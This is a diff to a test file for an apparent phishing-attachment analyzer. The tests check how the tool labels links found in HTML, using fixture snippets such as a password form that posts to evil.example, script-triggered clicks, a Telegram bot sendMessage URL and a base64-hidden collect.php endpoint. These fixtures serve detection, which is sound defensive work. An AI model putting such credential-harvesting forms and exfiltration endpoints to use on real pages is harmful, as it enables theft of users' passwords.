@@ -667,7 +667,7 @@ tests['attachment block lists text, form/script notes and hidden links'] = funct
   check(contains(msg, 'Attachment: Rechnung_4711.html'), 'html attachment listed')
   check(contains(msg, '1 form(s), password input field, script'), 'html notes')
   check(contains(msg, 'script decodes hidden data'), 'atob noted')
-  check(contains(msg, 'Link (in the HTML source): https://api.telegram.org/bot123:ABC/sendMessage'),
+  check(contains(msg, 'Link (receives what is typed in): https://api.telegram.org/bot123:ABC/sendMessage'),
     'script link found')
   check(contains(msg, 'Link (decoded from base64): https://smuggled.example/collect.php'), 'base64 link found')
   check(not contains(msg, 'w3.org'), 'doctype host ignored')
@@ -920,6 +920,8 @@ tests['clicked links and submitted forms are listed as such'] = function()
     ['<script>a.href="https://"+"evil.example/b";a.click()</script>'] = 'Link (clicked by a script): https://evil.example/b',
     [form .. '<script>document.forms[0].submit()</script>'] =
       'Link (form submitted by a script): https://evil.example/post',
+    ['<form action="https://evil.example/post"><input type="password"/></form>'] =
+      'Link (receives what is typed in): https://evil.example/post',
     [link .. form .. '<script>go.focus()</script>'] = false,
     [link .. form .. '<script>other.click()</script>'] = false,
     ['<h:a id="go" href="https://evil.example/c"/><script>go.click()</script>'] =
